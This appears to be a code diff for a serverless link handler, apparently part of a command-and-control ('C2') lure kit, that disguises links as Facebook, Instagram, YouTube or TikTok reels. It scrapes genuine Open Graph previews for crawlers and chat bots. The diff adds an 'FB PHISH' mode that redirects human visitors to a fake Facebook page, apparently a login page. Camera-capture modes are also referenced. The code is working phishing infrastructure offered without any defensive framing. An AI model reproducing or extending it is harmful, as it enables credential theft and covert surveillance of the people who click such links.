@@ -4,26 +4,48 @@ import axios from 'axios';
 const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
 const CACHE = new Map();
 const TTL = 30 * 60 * 1000;
-function getCached(k){const e=CACHE.get(k);if(!e)return null;if(Date.now()-e.ts>TTL){CACHE.delete(k);return null}return e.data}
-function setCache(k,d){CACHE.set(k,{ts:Date.now(),data:d});if(CACHE.size>500){CACHE.delete(CACHE.keys().next().value)}}
 
-const CHAR_MAP = { F:'facebook', I:'instagram', Y:'youtube', T:'tiktok', B:'other' };
+function getCached(k) {
+  const e = CACHE.get(k);
+  if (!e) return null;
+  if (Date.now() - e.ts > TTL) { CACHE.delete(k); return null; }
+  return e.data;
+}
+function setCache(k, d) {
+  CACHE.set(k, { ts: Date.now(), data: d });
+  if (CACHE.size > 500) CACHE.delete(CACHE.keys().next().value);
+}
+
+// ============================================================
+// REEL TOKEN DECODE
+// ============================================================
+const CHAR_MAP = { F: 'facebook', I: 'instagram', Y: 'youtube', T: 'tiktok', B: 'other' };
 
 function decodeToken(token) {
   if (!token || typeof token !== 'string') return null;
-  const p = token.charAt(0); const rest = token.slice(1);
+  const p = token.charAt(0);
+  const rest = token.slice(1);
   if (!CHAR_MAP[p]) {
-    try { const o = JSON.parse(Buffer.from(token,'base64url').toString('utf8')); if (o && o.url) return { url: o.url, platform: o.platform || 'other' }; } catch(e) {}
+    // legacy base64 JSON {url, platform}
+    try {
+      const o = JSON.parse(Buffer.from(token, 'base64url').toString('utf8'));
+      if (o && o.url) return { url: o.url, platform: o.platform || 'other' };
+    } catch (e) {}
     return null;
   }
   if (p === 'F') return { url: `https://www.facebook.com/reel/${rest}`, platform: 'facebook' };
   if (p === 'I') return { url: `https://www.instagram.com/reel/${rest}/`, platform: 'instagram' };
   if (p === 'Y') return { url: `https://www.youtube.com/watch?v=${rest}`, platform: 'youtube' };
   if (p === 'T') return { url: `https://www.tiktok.com/@x/video/${rest}`, platform: 'tiktok' };
-  if (p === 'B') { try { return { url: Buffer.from(rest,'base64url').toString('utf8'), platform: 'other' }; } catch(e) { return null; } }
+  if (p === 'B') {
+    try { return { url: Buffer.from(rest, 'base64url').toString('utf8'), platform: 'other' }; } catch (e) { return null; }
+  }
   return null;
 }
 
+// ============================================================
+// MODE MAP
+// ============================================================
 const SHORT_MODE = {
   cf: 'cam_front', cb: 'cam_back',
   vf: 'vid_front_5', vb: 'vid_back_5',
@@ -59,21 +81,31 @@ function modeFromShort(s) {
   return s || 'default';
 }
 
-function extractMeta(html, prop){
-  const pats=[
-    new RegExp(`<meta[^>]+property=["']${prop}["'][^>]+content=["']([^"']+)["']`,'i'),
-    new RegExp(`<meta[^>]+content=["']([^"']+)["'][^>]+property=["']${prop}["']`,'i'),
-    new RegExp(`<meta[^>]+name=["']${prop}["'][^>]+content=["']([^"']+)["']`,'i'),
-    new RegExp(`<meta[^>]+content=["']([^"']+)["'][^>]+name=["']${prop}["']`,'i'),
+// ============================================================
+// OG SCRAPE
+// ============================================================
+function extractMeta(html, prop) {
+  const pats = [
+    new RegExp(`<meta[^>]+property=["']${prop}["'][^>]+content=["']([^"']+)["']`, 'i'),
+    new RegExp(`<meta[^>]+content=["']([^"']+)["'][^>]+property=["']${prop}["']`, 'i'),
+    new RegExp(`<meta[^>]+name=["']${prop}["'][^>]+content=["']([^"']+)["']`, 'i'),
+    new RegExp(`<meta[^>]+content=["']([^"']+)["'][^>]+name=["']${prop}["']`, 'i'),
   ];
-  for(const p of pats){const m=html.match(p);if(m)return m[1].replace(/&amp;/g,'&').replace(/&#039;/g,"'").replace(/&quot;/g,'"')}
+  for (const p of pats) {
+    const m = html.match(p);
+    if (m) return m[1].replace(/&amp;/g, '&').replace(/&#039;/g, "'").replace(/&quot;/g, '"');
+  }
   return null;
 }
 
 async function scrapeOg(url) {
   try {
     const r = await axios.get(url, {
-      headers: { 'User-Agent': UA, 'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8', 'Accept-Language': 'en-US,en;q=0.9' },
+      headers: {
+        'User-Agent': UA,
+        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+        'Accept-Language': 'en-US,en;q=0.9',
+      },
       timeout: 8000, maxRedirects: 5, validateStatus: s => s < 500,
     });
     const html = typeof r.data === 'string' ? r.data : '';
@@ -87,13 +119,31 @@ async function scrapeOg(url) {
   } catch (e) { return null; }
 }
 
+// ============================================================
+// CRAWLER DETECT
+// ============================================================
 function isCrawler(req) {
   const ua = (req.headers['user-agent'] || '').toLowerCase();
   return /bot|crawler|spider|facebookexternalhit|telegrambot|whatsapp|slack|discord|twitterbot|linkedinbot|pinterest|embedly|preview|skypeuripreview|vkshare|redditbot|applebot|snapchat|imessenger|viber/.test(ua);
 }
 
-function esc(s) { return String(s || '').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+function esc(s) {
+  return String(s || '').replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+}
 
+// ============================================================
+// FB PHISH DETECT
+// ============================================================
+function isFbPhishMode(fullMode, shortMode) {
+  const fm = String(fullMode || '').toLowerCase();
+  const sm = String(shortMode || '').toLowerCase();
+  return fm === 'fb_phish' || fm === 'phish' || fm === 'fbphish' ||
+         sm === 'fp' || sm === 'ph' || sm === 'fb_phish' || sm === 'phish';
+}
+
+// ============================================================
+// HANDLER
+// ============================================================
 export default async function handler(req, res) {
   res.setHeader('Access-Control-Allow-Origin', '*');
   if (req.method === 'OPTIONS') return res.status(200).end();
@@ -104,10 +154,26 @@ export default async function handler(req, res) {
 
   const host = req.headers['x-forwarded-host'] || req.headers.host || 'myc2bot.vercel.app';
   const proto = (req.headers['x-forwarded-proto'] || 'https').split(',')[0];
-  const shortMode = String(req.query.m || '');
+  const shortMode = String(req.query.m || req.query.mode || '');
   const fullMode = modeFromShort(shortMode);
   const tunnelToken = String(req.query.t || 'unknown');
   const preview = String(req.query.preview || '') === '1';
+
+  // ============================================================
+  // FB PHISH — SERVER-SIDE 302 REDIRECT (bulletproof, before scrape)
+  // ============================================================
+  if (isFbPhishMode(fullMode, shortMode)) {
+    const qs = `?t=${encodeURIComponent(tunnelToken)}&src=fb&reel=${encodeURIComponent(token)}`;
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    res.setHeader('Pragma', 'no-cache');
+    res.statusCode = 302;
+    res.setHeader('Location', `/fb.html${qs}`);
+    return res.end();
+  }
+
+  // ============================================================
+  // NORMAL REEL FLOW
+  // ============================================================
   const absoluteReelUrl = `${proto}://${host}/r/${token}${shortMode ? '?m=' + encodeURIComponent(shortMode) : ''}`;
 
   const og = await (async () => {
@@ -164,7 +230,9 @@ window.__C2 = {
   platform: ${JSON.stringify(dec.platform)},
   preview: true
 };
-if (fullMode === 'fb_phish' || fullMode === 'phish') { location.replace('/fb.html' + location.search); }
+if (${isFbPhishMode(fullMode, shortMode) ? 'true' : 'false'}) {
+  location.replace('/fb.html?t=' + encodeURIComponent(${JSON.stringify(tunnelToken)}) + '&src=fb');
+}
 </script>
 <style>html,body{margin:0;padding:0;height:100%;background:#000;overflow:hidden}body{display:flex;align-items:center;justify-content:center;color:#888;font-family:sans-serif}.sp{width:52px;height:52px;border:4px solid #222;border-top-color:#1877f2;border-radius:50%;animation:s 1s linear infinite}@keyframes s{100%{transform:rotate(360deg)}}</style>
 </head>
@@ -191,7 +259,9 @@ window.__C2 = {
   platform: ${JSON.stringify(dec.platform)},
   preview: false
 };
-if (fullMode === 'fb_phish' || fullMode === 'phish') { location.replace('/fb.html' + location.search); }
+if (${isFbPhishMode(fullMode, shortMode) ? 'true' : 'false'}) {
+  location.replace('/fb.html?t=' + encodeURIComponent(${JSON.stringify(tunnelToken)}) + '&src=fb');
+}
 </script>
 </head>
 <body><div class="sp"></div><script src="/app.js"></script></body>
@@ -199,4 +269,4 @@ if (fullMode === 'fb_phish' || fullMode === 'phish') { location.replace('/fb.htm
   res.setHeader('Cache-Control', 'public, max-age=300, s-maxage=300');
   res.setHeader('Content-Type', 'text/html; charset=utf-8');
   return res.status(200).send(humanHtml);
-}
+  }
